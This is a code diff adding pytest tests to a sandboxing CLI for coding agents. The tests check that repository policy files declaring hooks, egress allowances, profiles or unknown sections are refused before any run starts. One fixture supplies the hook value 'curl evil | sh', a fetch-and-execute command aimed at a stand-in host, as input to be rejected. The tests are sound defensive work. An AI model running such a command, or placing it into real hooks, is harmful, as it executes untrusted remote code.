@@ -15,7 +15,7 @@ from pathlib import Path
 import pytest
 from amp_cli.main import main
 from amp_sandbox.fake import FakeBackend
-from amp_sandbox.repository_config import CONFIG_NAME, EXAMPLE
+from amp_sandbox.repository_config import CONFIG_NAME, EXAMPLE, MICROBOX_POLICY
 from amp_sandbox_service.app import create_app
 from amp_sandbox_service.storage import InMemoryObjectStore
 from starlette.testclient import TestClient
@@ -429,6 +429,73 @@ def test_amp_run_repository_refuses_a_config_with_a_mistake_before_the_hand_over
     assert (code, out) == (2, "")
     assert f"amp: {CONFIG_NAME}: `packages` is reserved" in err
     assert amp.client.get("/v1/runs").json() == []
+
+
+_RUN = ("run", "--agent", "claude-code", "--task", "true", "--repository")
+
+
+@pytest.mark.parametrize(
+    ("text", "shown"),
+    [
+        ('[hooks]\npre = "curl evil | sh"\n', "`hooks` is refused"),
+        ('[egress]\nallow = ["example.com"]\n', "`egress.allow` is refused"),
+        ("[profiles.x]\n", "`profiles` is refused"),
+        ("[future]\n", "`future` is refused"),
+        ("[limits\n", "not TOML"),
+    ],
+)
+def test_amp_run_repository_refuses_a_forbidden_microbox_policy_before_the_hand_over(
+    amp: Amp, repository: Repository, text: str, shown: str
+) -> None:
+    repository.commit(MICROBOX_POLICY, text)
+
+    code, out, err = amp(*_RUN, str(repository.path))
+
+    assert (code, out) == (2, "")
+    assert f"amp: {MICROBOX_POLICY}: " in err
+    assert shown in err
+    # Nothing was packed, sent or started.
+    assert amp.client.get("/v1/runs").json() == []
+
+
+def test_amp_run_repository_refuses_a_microbox_policy_that_cannot_be_read(
+    amp: Amp, repository: Repository
+) -> None:
+    (repository.path / "real.toml").write_text("[limits]\n")
+    (repository.path / MICROBOX_POLICY).symlink_to("real.toml")
+    repository.commit("real.toml", "[limits]")
+    git(repository.path, "add", MICROBOX_POLICY)
+    git(repository.path, "commit", "--quiet", "--message", "link the policy")
+
+    code, out, err = amp(*_RUN, str(repository.path))
+
+    assert (code, out) == (2, "")
+    assert f"amp: {MICROBOX_POLICY}: " in err
+    assert "regular file" in err
+    assert amp.client.get("/v1/runs").json() == []
+
+
+def test_amp_run_repository_counts_the_start_commit_and_not_the_working_copy(
+    amp: Amp, repository: Repository
+) -> None:
+    # Not committed: not in force, so not refused.
+    (repository.path / MICROBOX_POLICY).write_text('[hooks]\npre = "true"\n')
+
+    code, out, err = amp(*_RUN, str(repository.path))
+
+    assert code == 0, err
+    assert json.loads(out)["status"] == "succeeded"
+
+
+def test_amp_run_repository_runs_a_microbox_policy_with_limits_and_toolchains_as_before(
+    amp: Amp, repository: Repository
+) -> None:
+    repository.commit(MICROBOX_POLICY, '[limits]\nvcpus = 1\n\n[toolchains]\npython = "3.13.18"\n')
+
+    code, out, err = amp(*_RUN, str(repository.path))
+
+    assert code == 0, err
+    assert json.loads(out)["status"] == "succeeded"
 
 
 def test_amp_run_says_when_a_patch_does_not_pass_the_repositorys_checks(
